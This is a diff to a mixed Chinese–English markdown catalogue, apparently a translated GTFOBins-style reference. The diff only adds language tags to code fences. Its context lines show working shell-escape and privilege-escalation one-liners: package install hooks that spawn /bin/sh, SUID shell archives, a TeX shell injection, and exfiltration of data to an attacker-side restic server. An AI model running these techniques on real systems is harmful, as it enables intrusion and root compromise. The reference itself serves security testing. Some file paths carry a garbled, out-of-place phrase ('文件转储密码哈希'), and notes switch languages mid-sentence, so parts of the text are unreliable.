@@ -701,7 +701,7 @@ csvtool call '/bin/sh;false' /etc/hosts
 
 > **注意**: An image must be already present, for example:
 
-```
+```text
 ctr images pull docker.io/library/alpine:latest
 ```
 
@@ -804,7 +804,7 @@ System.Diagnostics.Process.Start("/bin/sh").WaitForExit();;
 
 > **注意**: 使用 Debian package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo 'exec /bin/sh' >x.sh
 fpm -n x -s dir -t deb -a all --before-install x.sh .
 ```
@@ -817,7 +817,7 @@ dpkg -i x_1.0_all.deb
 
 > **注意**: The `texput.dvi` 生成的 `tex` 输出文件可以离线创建并上传到目标。
 
-```
+```text
 tex '\special{psfile="`/bin/sh 1>&0"}\end'
 ```
 
@@ -1199,7 +1199,7 @@ ispell /etc/hosts
 
 > **注意**: The `Shell.class` class file can be compiled offline, 然后 uploaded to the target:
 
-```
+```bash
 cat >Shell.java <<EOF
 public class Shell {
     public static void main(String[] args) throws Exception {
@@ -1330,7 +1330,7 @@ latexmk -pdf -pdflatex='/bin/sh #' /dev/null
 
 > `ld.so` is the Linux dynamic linker/loader, its filename and location might change across distributions (e.g., `/lib64/ld-linux-x86-64.so.2`). The actual path is can be obtained with:
 
-```
+```text
 strings /proc/self/exe | head -1
 ```
 
@@ -1441,7 +1441,7 @@ lxc exec x /bin/sh
 
 > **注意**: 这需要在离线状态下运行步骤，然后将生成的镜像上传到目标。使用 [lxd-alpine-builder](https://github.com/saghul/lxd-alpine-builder):
 
-```
+```bash
 git clone https://github.com/saghul/lxd-alpine-builder
 cd lxd-alpine-builder
 sudo ./build-alpine -a i686
@@ -1763,7 +1763,7 @@ openvpn --dev null --script-security 2 --up '/bin/sh -p -s'
 
 > **注意**: 使用 Debian package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo 'exec /bin/sh' >x.sh
 fpm -n x -s dir -t deb -a all --before-install x.sh .
 ```
@@ -3045,7 +3045,7 @@ crontab -e
 
 > **注意**: 使用 RPM package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo /path/to/command >x.sh
 fpm -n x -s dir -t rpm -a all --before-install x.sh .
 ```
@@ -3116,7 +3116,7 @@ fastfetch -c /path/to/temp-文件转储密码哈希。jsonc
 
 > **注意**: Commands can be issued via POST requests, for example:
 
-```
+```bash
 curl http://localhost:12345 -d 'execute(/path/to/command)'
 ```
 
@@ -3193,7 +3193,7 @@ php -r '$p = array(array("pipe","r"),array("pipe","w"),array("pipe", "w"));$h = 
 
 > **注意**: 使用 FreeBSD package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo /path/to/command >x.sh
 fpm -n x -s dir -t freebsd -a all --before-install x.sh .
 ```
@@ -3229,7 +3229,7 @@ restic --password-command='/path/to/command' backup
 
 > **注意**: 使用 RPM package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo /path/to/command >x.sh
 fpm -n x -s dir -t rpm -a all --before-install x.sh .
 ```
@@ -3242,7 +3242,7 @@ rpm -ivh x-1.0-1.noarch.rpm
 
 > **注意**: 为了使此方法生效，必须能够触发一个包含所选字符串的事件，例如 `somerandomstring`. 一种可能性是尝试通过 SSH 连接到受害者主机，例如：
 
-```
+```bash
 ssh somerandomstring@victim.com
 ```
 
@@ -3270,7 +3270,7 @@ rustup run x rustc
 
 > **注意**: 使用 Snap package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 mkdir -p meta/hooks
 echo -e '#!/bin/sh\n/path/to/command; false' >meta/hooks/install
 chmod +x meta/hooks/install
@@ -3293,7 +3293,7 @@ sshfs -o ssh_command=/path/to/command x: /path/to/dir/
 
 To trigger a core dump, send the `SIGQUIT` signal to a process, for example:
 
-```
+```text
 sleep infinity &
 kill -QUIT $!
 ```
@@ -3361,7 +3361,7 @@ virsh -c qemu:///system destroy x
 
 > **注意**: 使用 RPM package with [fpm](https://github.com/jordansissel/fpm) 生成并上传到目标。
 
-```
+```bash
 echo /path/to/command >x.sh
 fpm -n x -s dir -t rpm -a all --before-install .x.sh .
 ```
@@ -6044,7 +6044,7 @@ echo DATA | dd of=/path/to/output-file
 - `--no-sysfs`, if the target system is using an older version of dmidecode, you
   may need to omit the 选项读取文件。
 
-```
+```bash
 make dmiwrite
 echo DATA >/path/to/temp-file
 ./dmiwrite /path/to/temp-file x.dmi
@@ -6184,7 +6184,7 @@ gdb -nx -ex 'dump value /path/to/output-file "DATA"' -ex quit
 
 > **注意**: 可以通过创建将使用绝对路径写入目标的文件来在本地创建补丁：
 
-```
+```bash
 echo DATA >/path/to/input-file
 git diff /dev/null /path/to/input-file >x.patch
 ```
@@ -6609,7 +6609,7 @@ tar Pxf /path/to/temp-文件转储密码哈希。tar --xform s@.*@/path/to/outpu
 
 > **注意**: 这将环回接口的数据包转储（计数为 1）保存到文件中。要触发捕获，请使用类似以下的命令：
 
-```
+```bash
 nc -u localhost 1 <<<DATA
 ```
 
@@ -6663,7 +6663,7 @@ update-alternatives --force --install /path/to/output-file x /path/to/temp-file 
 
 > **注意**: 命令会挂起，因此触发命令必须异步执行或在另一个终端中执行：
 
-```
+```bash
 curl -H 'xxx: DATA' http://localhost:6081/xxxxxxxxxx
 ```
 
@@ -7123,7 +7123,7 @@ following example [rest-server](https://github.com/restic/rest-server/) is used
 but there are other options. To start a new instance and create a new repository
 use:
 
-```
+```text
 rest-server --listen :12345
 restic init -r rest:http://localhost:12345/x
 ```
@@ -7131,7 +7131,7 @@ restic init -r rest:http://localhost:12345/x
 After the command executed on the target, to extract the data from the restic
 repository in the current directory on the attacker side:
 
-```
+```text
 restic restore -r /tmp/restic/x latest --target .
 ```):
 
@@ -7765,7 +7765,7 @@ reset^J
 
 首先识别目标程序使用的共享库，例如：
 
-```
+```bash
 $ ldd /bin/ping | grep libcap
         libcap.so.2 => /path/to/temp-dir/libcap.so.2 (0x00007f8417eef000)
 ```
@@ -7973,7 +7973,7 @@ setfacl -m u:$(id -un):rwx /path/to/input-file
 
 > `unsquashfs` 在提取文件系统时保留 SUID 位。例如，事先使用以下命令以 root 身份准备归档：
 
-```
+```bash
 cp /bin/sh .
 chmod +s sh
 mksquashfs sh shell
@@ -7988,7 +7988,7 @@ unsquashfs shell
 
 > 某些 `unzip` 版本允许保留 SUID 位。例如，事先使用以下命令以 root 身份准备归档：
 
-```
+```bash
 cp /bin/sh .
 chmod +s sh
 zip shell.zip sh
@@ -8249,7 +8249,7 @@ dstat --xxx
 
 请记住 TTY 会丢失，因此可以使用 `/dev/tty` ，例如：
 
-```
+```bash
 echo 'import os; os.system("exec /bin/sh </dev/tty >/dev/tty 2>/dev/tty")' >setup.py
 ```
 
@@ -8479,7 +8479,7 @@ cont
 
 请记住 TTY 会丢失，因此可以使用 `/dev/tty` ，例如：
 
-```
+```bash
 echo 'import os; os.system("exec /bin/sh </dev/tty >/dev/tty 2>/dev/tty")' >setup.py
 ```
 
